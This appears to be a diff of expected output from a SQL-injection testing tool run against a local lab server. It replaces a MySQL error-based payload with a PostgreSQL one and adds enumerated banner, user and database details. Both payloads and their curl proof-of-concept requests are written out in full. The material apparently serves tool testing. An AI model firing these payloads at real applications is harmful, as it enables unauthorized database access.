@@ -2,15 +2,18 @@ $ sqlex -u 'http://127.0.0.1:8000/pg/error?id=1' -t E -b --flush-session --banne
 
 [INFO] testing 'GET' parameter 'id'
 [SUCCESS] 'id' is vulnerable
-  Backend  : MySQL
+  Backend  : PostgreSQL
   Technique: error-based
-  Title    : MySQL >= 5.1 AND string error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (UPDATEXML)
-  Payload  :  AND UPDATEXML(0,CONCAT_WS('(', '~','r0oth3x49','~'),0)#
+  Title    : PostgreSQL AND error-based - WHERE or HAVING clause
+  Payload  :  AND 9141=CAST(((CHR(114)||CHR(48)||CHR(111)||CHR(116)||CHR(104)||CHR(51)||CHR(120)||CHR(52)||CHR(57)||CHR(126)))||1337::text||(CHR(126)||CHR(69)||CHR(78)||CHR(68)) AS NUMERIC)-- wXyW
   Evidence : DBMS error message reflected the injected expression's result in the response body
 
-[POC] curl -sS -k -i 'http://127.0.0.1:8000/pg/error?id=1%20AND%20UPDATEXML%280%2CCONCAT_WS%28%27%28%27%2C%20%27~%27%2C%27r0oth3x49%27%2C%27~%27%29%2C0%29%23'
+[POC] curl -sS -k -i 'http://127.0.0.1:8000/pg/error?id=1%20AND%209141%3DCAST%28%28%28CHR%28114%29%7C%7CCHR%2848%29%7C%7CCHR%28111%29%7C%7CCHR%28116%29%7C%7CCHR%28104%29%7C%7CCHR%2851%29%7C%7CCHR%28120%29%7C%7CCHR%2852%29%7C%7CCHR%2857%29%7C%7CCHR%28126%29%29%29%7C%7C1337%3A%3Atext%7C%7C%28CHR%28126%29%7C%7CCHR%2869%29%7C%7CCHR%2878%29%7C%7CCHR%2868%29%29%20AS%20NUMERIC%29--%20wXyW'
 
+[INFO] banner: 'PostgreSQL 16.14 on x86_64-pc-linux-musl, compiled by gcc (Alpine 15.2.0) 15.2.0, 64-bit'
+[INFO] current user: 'lab'
+[INFO] current database: 'public'
 
-[STATS] 208 requests in 1.9s
+[STATS] 331 requests in 2.9s
 
-[exit=0] [wall=1.9s]
+[exit=0] [wall=2.9s]
